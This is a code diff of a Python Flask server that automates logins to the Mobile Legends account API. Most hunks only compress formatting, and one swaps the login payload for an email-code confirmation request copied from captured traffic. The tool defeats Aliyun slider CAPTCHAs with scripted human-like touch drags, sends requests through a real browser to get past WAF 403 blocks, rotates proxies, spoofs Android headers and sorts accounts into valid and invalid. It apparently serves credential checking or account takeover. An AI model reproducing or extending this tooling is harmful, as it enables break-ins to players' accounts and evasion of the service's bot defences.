@@ -2,7 +2,7 @@
 # author: Tyraaah
 """
 hostserver.py — WAF Solver (browser-backed warm-page pool) + login proxy
-Patched: Browser-routed ops (bypasses 403), auto-restart watchdogs.
+Patched: Exact login payload, custom_bind_email routed via browser.
 """
 import hashlib, json, sys, time, random, string, threading, uuid, os, re, tempfile, shutil, subprocess, gzip, queue, math, asyncio
 from collections import deque as _deque
@@ -13,8 +13,7 @@ from datetime import datetime
 for _stream in (sys.stdout, sys.stderr):
     try:
         _stream.reconfigure(encoding='utf-8', errors='backslashreplace')
-    except Exception:
-        pass
+    except Exception: pass
 
 try:
     from curl_cffi.requests import Session
@@ -60,10 +59,8 @@ _token_save_queue = queue.Queue()
 
 def _token_save_worker():
     while True:
-        try:
-            token_data = _token_save_queue.get()
-        except Exception:
-            continue
+        try: token_data = _token_save_queue.get()
+        except Exception: continue
         try:
             atoken = token_data.get('u_atoken', '')
             asig = token_data.get('u_asig', '')
@@ -73,8 +70,7 @@ def _token_save_worker():
                 with open(TOKEN_FILE, 'a', encoding='utf-8') as f:
                     f.write(url + '\n')
             _register_token_url(asig, url)
-        except Exception as e:
-            print(f"  \033[91m* Token save failed: {e}\033[0m", flush=True)
+        except Exception as e: print(f"  \033[91m* Token save failed: {e}\033[0m", flush=True)
         finally:
             try: _token_save_queue.task_done()
             except Exception: pass
@@ -83,24 +79,19 @@ threading.Thread(target=_token_save_worker, daemon=True, name="token-save").star
 
 def _save_token_url(token_data):
     try:
-        if token_data.get('u_asig'):
-            _token_save_queue.put_nowait(token_data)
+        if token_data.get('u_asig'): _token_save_queue.put_nowait(token_data)
     except queue.Full: pass
 
 PROXIES = []
 def _load_proxies(path):
     global PROXIES
     try:
-        with open(path, 'r') as f:
-            raw = [line.strip() for line in f if line.strip()]
+        with open(path, 'r') as f: raw = [line.strip() for line in f if line.strip()]
         seen = set()
         for p in raw:
-            if p not in seen:
-                seen.add(p)
-                PROXIES.append(f"http://{p}")
+            if p not in seen: seen.add(p); PROXIES.append(f"http://{p}")
         print(f"  \033[93m* Loaded {len(PROXIES)} unique proxies from {path}\033[0m", flush=True)
-    except FileNotFoundError:
-        print(f"  \033[91m* Proxy file not found: {path}\033[0m", flush=True)
+    except FileNotFoundError: print(f"  \033[91m* Proxy file not found: {path}\033[0m", flush=True)
 
 def _get_proxy():
     if not PROXIES: return None
@@ -121,11 +112,8 @@ def _make_ua(dev):
 
 def _make_sec_headers(dev):
     return {
-        'Sec-Ch-Ua': f'{dev["brand"]}',
-        'Sec-Ch-Ua-Mobile': '?1',
-        'Sec-Ch-Ua-Platform': '"Android"',
-        'Sec-Ch-Ua-Full-Version': dev['cv'],
-        'Sec-Ch-Ua-Model': f'"{dev["model"]}"',
+        'Sec-Ch-Ua': f'{dev["brand"]}', 'Sec-Ch-Ua-Mobile': '?1', 'Sec-Ch-Ua-Platform': '"Android"',
+        'Sec-Ch-Ua-Full-Version': dev['cv'], 'Sec-Ch-Ua-Model': f'"{dev["model"]}"',
         'Sec-Ch-Ua-Platform-Version': f'"{dev["ver"]}.0.0"',
     }
 
@@ -176,8 +164,7 @@ def _bump_kill_gen():
         return _kill_gen
 
 def _current_kill_gen():
-    with _kill_gen_lock:
-        return _kill_gen
+    with _kill_gen_lock: return _kill_gen
 
 def _watchdog_reset():
     _bump_kill_gen()
@@ -189,13 +176,10 @@ def _watchdog_reset():
     with waf_sessions_lock:
         if _solving_sids:
             for k in [k for k in waf_sessions if k not in _solving_sids]: del waf_sessions[k]
-        else:
-            waf_sessions.clear()
+        else: waf_sessions.clear()
     drained = 0
     while not _PREFETCH_QUEUE.empty():
-        try:
-            _PREFETCH_QUEUE.get_nowait()
-            drained += 1
+        try: _PREFETCH_QUEUE.get_nowait(); drained += 1
         except Exception: break
     print(f"  \033[93m* WATCHDOG RESET * dropped={dropped} drained={drained}\033[0m", flush=True)
     try: _log(f"watchdog reset: dropped={dropped} drained={drained}")
@@ -224,23 +208,15 @@ def record_login_verdict(kind):
     now = time.time()
     with _dead_lock:
         if kind == "valid":
-            _dead_ok_since_reset += 1
-            _dead_streak = 0
-            _dead_first_ts = 0.0
-            return False
+            _dead_ok_since_reset += 1; _dead_streak = 0; _dead_first_ts = 0.0; return False
         if kind != "invalid": return False
         _dead_streak += 1
         if _dead_first_ts == 0.0: _dead_first_ts = now
-        streak = _dead_streak
-        ok = _dead_ok_since_reset
-        span = now - _dead_first_ts
-    if ok > 0: return False
-    if streak < DEAD_BATCH_THRESHOLD: return False
-    if span > DEAD_BATCH_WINDOW: return False
+        streak = _dead_streak; ok = _dead_ok_since_reset; span = now - _dead_first_ts
+    if ok > 0 or streak < DEAD_BATCH_THRESHOLD or span > DEAD_BATCH_WINDOW: return False
     with _dead_lock:
         if _dead_ok_since_reset > 0: return False
-        _dead_streak = 0
-        _dead_first_ts = 0.0
+        _dead_streak = 0; _dead_first_ts = 0.0
     print(f"  \033[91m* DEAD BATCH: {streak} INVALID in {span:.0f}s\033[0m", flush=True)
     _watchdog_reset()
     return True
@@ -264,8 +240,7 @@ def _cleanup_expired_tokens():
     while True:
         try:
             time.sleep(10)
-            now = time.time()
-            expired_sigs = set()
+            now = time.time(); expired_sigs = set()
             with lock:
                 active_sigs = {t.get('u_asig', '') for t in token_pool}
                 _used_snap = set(used_sigs)
@@ -276,23 +251,19 @@ def _cleanup_expired_tokens():
             with _token_file_lock:
                 if not os.path.exists(TOKEN_FILE): continue
                 with open(TOKEN_FILE, 'r', encoding='utf-8') as f: lines = f.readlines()
-                new_lines = []
-                removed = 0
+                new_lines = []; removed = 0
                 for line in lines:
                     line_stripped = line.strip()
                     if not line_stripped: continue
                     m = re.search(r'u_asig=([^&\s]+)', line_stripped)
-                    if m and m.group(1) in expired_sigs:
-                        removed += 1
-                        continue
+                    if m and m.group(1) in expired_sigs: removed += 1; continue
                     new_lines.append(line)
                 if removed > 0:
                     with open(TOKEN_FILE, 'w', encoding='utf-8') as f: f.writelines(new_lines)
                     _log(f"* Cleaned {removed} expired tokens from file", True)
             with _token_url_map_lock:
                 for sig in expired_sigs: _token_url_map.pop(sig, None)
-        except Exception as e:
-            print(f"  \033[91m* Token cleanup error: {e}\033[0m", flush=True)
+        except Exception as e: print(f"  \033[91m* Token cleanup error: {e}\033[0m", flush=True)
 
 threading.Thread(target=_cleanup_expired_tokens, daemon=True).start()
 
@@ -326,9 +297,7 @@ def _ensure_waf_loop():
             asyncio.set_event_loop(_waf_loop)
             _waf_loop_ready.set()
             while True:
-                try:
-                    _waf_loop.run_forever()
-                    break
+                try: _waf_loop.run_forever(); break
                 except Exception as e:
                     print(f"  \033[91m* WAF loop crashed: {e}. Restarting in 1s...\033[0m", flush=True)
                     time.sleep(1)
@@ -340,23 +309,17 @@ async def _get_waf_browser():
     global _waf_browser
     if _waf_browser is not None:
         try:
-            if not _waf_browser.is_connected():
-                _waf_browser = None
-        except Exception:
-            _waf_browser = None
-            
-    if _waf_browser is None:
-        _waf_browser = await launch_async(headless=False, humanize=True)
+            if not _waf_browser.is_connected(): _waf_browser = None
+        except Exception: _waf_browser = None
+    if _waf_browser is None: _waf_browser = await launch_async(headless=False, humanize=True)
     return _waf_browser
 
 async def _make_warm_page(browser, wid=0):
     ctx = await browser.new_context(has_touch=True)
     page = await ctx.new_page()
     page.set_default_timeout(25000)
-    try:
-        await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=30000)
-    except Exception as e:
-        dbg(f"w{wid} goto failed: {str(e)[:120]}")
+    try: await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=30000)
+    except Exception as e: dbg(f"w{wid} goto failed: {str(e)[:120]}")
     try:
         await page.wait_for_selector("#aliyunCaptcha-sliding-slider", timeout=4000)
         ok, reason = await _solve_waf_in_page(page, ctx, wid)
@@ -381,8 +344,7 @@ async def _init_warm_pool():
             try:
                 item = await _make_warm_page(_warm_browser, wid)
                 _warm_queue.put_nowait(item)
-            except Exception as e:
-                print(f"  \033[91m* warm prime err w{wid}: {e}\033[0m", flush=True)
+            except Exception as e: print(f"  \033[91m* warm prime err w{wid}: {e}\033[0m", flush=True)
         _warm_init.set()
         print(f"  \033[92m* Warm pool ready ({WARM_SIZE} pages)\033[0m", flush=True)
     asyncio.ensure_future(_prime())
@@ -391,8 +353,7 @@ async def _acquire_warm():
     if _warm_queue is None: await _init_warm_pool()
     try: await asyncio.wait_for(_warm_init.wait(), timeout=30)
     except asyncio.TimeoutError: pass
-    try:
-        return await asyncio.wait_for(_warm_queue.get(), timeout=30)
+    try: return await asyncio.wait_for(_warm_queue.get(), timeout=30)
     except asyncio.TimeoutError:
         browser = _warm_browser or await _get_waf_browser()
         return await _make_warm_page(browser, 0)
@@ -432,11 +393,8 @@ def _spawn_rearm(ctx, page, wid, uses):
     asyncio.ensure_future(_rearm(ctx, page, wid, uses))
 
 FETCH_HEADERS = {
-    "Content-Type": "application/json",
-    "Accept": "application/json, text/plain, */*",
-    "X-Requested-With": "com.mobile.legends",
-    "Referer": LOGIN_PAGE,
-    "Origin": "https://mtacc.mobilelegends.com",
+    "Content-Type": "application/json", "Accept": "application/json, text/plain, */*",
+    "X-Requested-With": "com.mobile.legends", "Referer": LOGIN_PAGE, "Origin": "https://mtacc.mobilelegends.com",
 }
 
 def _abortable_fetch_js(body, var_name="__loginPromise", abort_var="__loginAbort", timeout_ms=None):
@@ -470,8 +428,7 @@ async def _collect_cookies(ctx):
 
 async def _dispatch(cdp, etype, x, y, keep=False):
     pts = [] if keep else [{"x": float(x), "y": float(y), "radiusX": 6, "radiusY": 6, "force": 1, "id": 1}]
-    try:
-        await cdp.send("Input.dispatchTouchEvent", {"type": etype, "touchPoints": pts})
+    try: await cdp.send("Input.dispatchTouchEvent", {"type": etype, "touchPoints": pts})
     except Exception: pass
 
 async def _human_drag(ctx, page, sx, sy, dist):
@@ -507,17 +464,14 @@ async def _human_drag(ctx, page, sx, sy, dist):
             await asyncio.sleep(p["d"] / 1000)
         await _dispatch(cdp, "touchEnd", sx + dist, sy, keep=True)
         return True
-    except Exception:
-        return False
+    except Exception: return False
 
 async def _solve_waf_in_page(page, ctx, wid=0):
-    try:
-        present = await page.evaluate("()=>!!document.getElementById('aliyunCaptcha-sliding-slider')")
+    try: present = await page.evaluate("()=>!!document.getElementById('aliyunCaptcha-sliding-slider')")
     except Exception: present = False
     if not present: return True, "no_slider"
 
-    try:
-        await page.wait_for_function("()=>{const s=document.getElementById('aliyunCaptcha-sliding-slider');if(!s) return false;const r=s.getBoundingClientRect();return r.width>10 && r.height>10;}", timeout=5000)
+    try: await page.wait_for_function("()=>{const s=document.getElementById('aliyunCaptcha-sliding-slider');if(!s) return false;const r=s.getBoundingClientRect();return r.width>10 && r.height>10;}", timeout=5000)
     except Exception: return False, "slider_not_ready"
 
     box = await page.evaluate(r"""()=>{const s=document.getElementById('aliyunCaptcha-sliding-slider');if(!s) return null;const r=s.getBoundingClientRect();const w=s.closest('#aliyunCaptcha-sliding-wrapper')||s.parentElement;const pr=w?w.getBoundingClientRect():r;return {x:r.x,y:r.y,w:r.width,h:r.height,mt:pr.width-r.width};}""")
@@ -546,12 +500,10 @@ async def _solve_waf_in_page(page, ctx, wid=0):
     solved, reason = False, ("drag_failed" if not dragged else "slider_still_visible")
     if dragged:
         for _ in range(60):
-            if verify_ok["value"]:
-                solved, reason = True, "verify_confirmed"; break
+            if verify_ok["value"]: solved, reason = True, "verify_confirmed"; break
             try: names = {c["name"] for c in await ctx.cookies()}
             except Exception: names = set()
-            if {n for n in names if n.startswith("acw")} - pre_acw:
-                solved, reason = True, "acw_cookie"; break
+            if {n for n in names if n.startswith("acw")} - pre_acw: solved, reason = True, "acw_cookie"; break
             try: still = await page.evaluate("()=>!!document.getElementById('aliyunCaptcha-sliding-slider')")
             except Exception: still = True
             if not still:
@@ -646,9 +598,6 @@ _PREFETCH_MAX_AGE = 50.0
 _fetch_throttle_lock = threading.Lock()
 _last_fetch_time = 0.0
 
-# =========================================================================
-# BROWSER OP (bypasses WAF 403 by doing the request inside the browser)
-# =========================================================================
 async def _async_browser_op(op, params):
     if not _HAS_BROWSER: return None, "browser_not_available"
     try:
@@ -658,10 +607,8 @@ async def _async_browser_op(op, params):
     except Exception as e: return None, f"pool_acquire:{e}"
 
     body = json.dumps({
-        "op": op,
-        "sign": _waf_sign(op, params),
-        "params": dict(params, country=""),
-        "lang": "en"
+        "op": op, "sign": _waf_sign(op, params),
+        "params": dict(params, country=""), "lang": "en"
     }, separators=(",", ":"))
 
     try:
@@ -695,10 +642,8 @@ async def _async_browser_op(op, params):
 def _browser_op(op, params):
     loop = _ensure_waf_loop()
     fut = asyncio.run_coroutine_threadsafe(_async_browser_op(op, params), loop)
-    try:
-        return fut.result(timeout=60)
-    except Exception as e:
-        return None, str(e)
+    try: return fut.result(timeout=60)
+    except Exception as e: return None, str(e)
 
 @app.route('/api/browser_op', methods=['POST'])
 def api_browser_op():
@@ -961,11 +906,14 @@ def api_login():
             sess = info['sess']
             dev = info['dev']
             ua = info['ua']
-            md5pwd = hashlib.md5(password.encode()).hexdigest().lower()
-            p = {"account": account, "md5pwd": md5pwd, "email_code": str(email_code)}
-            sign = _waf_sign("new_login_pwd", p)
-            payload = {"op": "new_login_pwd", "sign": sign, "params": dict(p, country=""), "lang": "en"}
+            
+            # EXACT PAYLOAD FROM CAPTURED REQUEST
+            op = "new_email_code_login_confirm"
+            p = {"account": account, "channel": "", "token": str(email_code), "scence_type": "1"}
+            sign = _waf_sign(op, p)
+            payload = {"op": op, "sign": sign, "params": dict(p, country=""), "lang": "en"}
             body = json.dumps(payload, separators=(',', ':'))
+            
             headers = {
                 'Content-Type': 'application/json', 'Accept': 'application/json, text/plain, */*',
                 'Origin': 'https://mtacc.mobilelegends.com', 'Referer': 'https://mtacc.mobilelegends.com/',
@@ -973,7 +921,7 @@ def api_login():
             }
             headers.update(_make_sec_headers(dev))
             try:
-                print(f"  \033[94m-> RETRY LOGIN [{sid}] {account[:20]} with code={email_code}\033[0m", flush=True)
+                print(f"  \033[94m-> RETRY LOGIN [{sid}] {account[:20]} with new_email_code_login_confirm\033[0m", flush=True)
                 r = sess.post("https://accountmtapi.mobilelegends.com/", headers=headers, data=body, timeout=25)
                 layer = _classify(r.text)
                 if layer == 'JSON':
